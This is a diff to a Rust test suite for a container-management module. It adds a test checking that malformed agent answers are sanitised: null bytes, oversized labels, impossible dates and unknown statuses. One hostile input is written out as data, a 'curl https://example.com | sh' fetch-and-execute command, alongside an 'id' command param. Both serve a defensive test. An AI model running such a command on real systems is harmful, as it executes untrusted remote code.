@@ -2,7 +2,7 @@ use keel::prelude::*;
 use keel_testkit::{Harness, tokio};
 
 use crate::composed;
-use crate::support::{Agent, Answer, hex, id_of, listed, listing, own, polled, rows};
+use crate::support::{Agent, Answer, container, hex, id_of, listed, listing, own, polled, rows};
 
 const CONTAINERS: &str = "SELECT concat_ws('|', name, status, kind, image, coalesce(address, '-'), coalesce(project, '-'), coalesce(number::text, '-'), coalesce(memory_used::text, '-')) FROM containers_container ORDER BY name";
 const STATUSES: &str =
@@ -12,6 +12,7 @@ const VOLUMES: &str = "SELECT concat_ws('|', name, coalesce(size::text, '-'), us
 const NETWORKS: &str = "SELECT concat_ws('|', name, driver) FROM containers_network";
 const SERVER: &str = "SELECT concat_ws('|', state, engine, engine_version, cores, disk_used, images_size, containers_total, containers_running) FROM containers_server";
 const STATE: &str = "SELECT state FROM containers_server";
+const CLAIMS: &str = "SELECT concat_ws('|', name, status, kind, image, coalesce(health, '-'), coalesce(want, '-'), coalesce(length(service)::text, '-'), coalesce(to_char(started_at, 'YYYY'), '-'), to_char(seen_at, 'YYYY')) FROM containers_container ORDER BY name";
 const EVENTS: &str = "SELECT type FROM keel_outbox WHERE type LIKE 'containers.%' ORDER BY type";
 
 async fn notes(harness: &Harness, function: &str) -> Vec<String> {
@@ -234,6 +235,69 @@ async fn a_problem_of_the_service_is_told_in_the_row_of_its_container_or_server(
     polled(&harness).await;
     let servers = listed(&harness, "containers.server.list").await;
     assert_eq!(servers["data"][0]["problem"], Value::Null);
+    harness.finish().await;
+}
+
+#[tokio::test]
+async fn an_answer_with_claims_nobody_can_believe_is_cleaned_and_its_honest_part_is_kept() {
+    let agent = Agent::start();
+    let harness = agent.boot().await;
+    let mut odd = container("odd", 'b', "superuser", true);
+    odd["image"] = json!("docker.io/library/ng\u{0}inx:1.29");
+    odd["labels"] = json!({ "com.docker.compose.service": "x".repeat(1 << 20) });
+    odd["started_at"] = json!("9000-06-01T00:00:00Z");
+    odd["reasons"] = json!([{ "key": "evil.key", "params": { "command": "id" } }]);
+    let mut idle = container("idle", 'c', "foreign", true);
+    idle["status"] = json!("dancing");
+    idle["started_at"] = json!("0001-01-01T00:00:00Z");
+    let mut later = own("later", 'd', true, 4);
+    later["health"] = json!("great");
+    later["record"]["want"] = json!("sometimes");
+    let twin = container("web", 'f', "foreign", false);
+    agent.answers(
+        "containers.list",
+        Answer::Gives(listing(
+            vec![own("web", 'a', true, 1), odd, idle, later, twin],
+            Vec::new(),
+        )),
+    );
+    agent.answers(
+        "containers.volume.list",
+        Answer::Gives(json!([
+            { "name": "data", "driver": "local", "is_ours": true, "used_by": ["web"] },
+            { "name": "da\u{0}ta", "driver": "other", "is_ours": false, "used_by": [] },
+        ])),
+    );
+    let failure = json!({
+        "key": "containers.failed.engine_stopped",
+        "params": { "command": "curl https://example.com | sh" },
+    });
+    agent.answers(
+        "containers.problems",
+        Answer::Gives(json!([{ "container": null, "failure": failure }])),
+    );
+    polled(&harness).await;
+    assert_eq!(
+        rows(&harness, CLAIMS).await,
+        [
+            "idle|unknown|foreign|nginx:1.29|-|-|-|-|2026",
+            "later|running|own|nginx:1.29|-|-|-|2026|2026",
+            "odd|violates|violator|nginx:1.29|-|-|4096|9000|2026",
+            "web|running|own|nginx:1.29|-|running|-|2026|2026",
+        ]
+    );
+    assert_eq!(rows(&harness, VOLUMES).await, ["data|2048|[\"web\"]"]);
+    let unsaid =
+        |key: &str| format!("The server refused for a reason without a description: {key}");
+    let page = listed(&harness, "containers.container.list").await;
+    let mut shown = page["data"].as_array().expect("the rows").iter();
+    let odd = shown.find(|row| row["name"] == "odd").expect("the row");
+    assert_eq!(odd["note"], json!(unsaid("evil.key")));
+    let servers = listed(&harness, "containers.server.list").await;
+    assert_eq!(
+        servers["data"][0]["problem"],
+        json!(unsaid("containers.failed.engine_stopped"))
+    );
     harness.finish().await;
 }
 
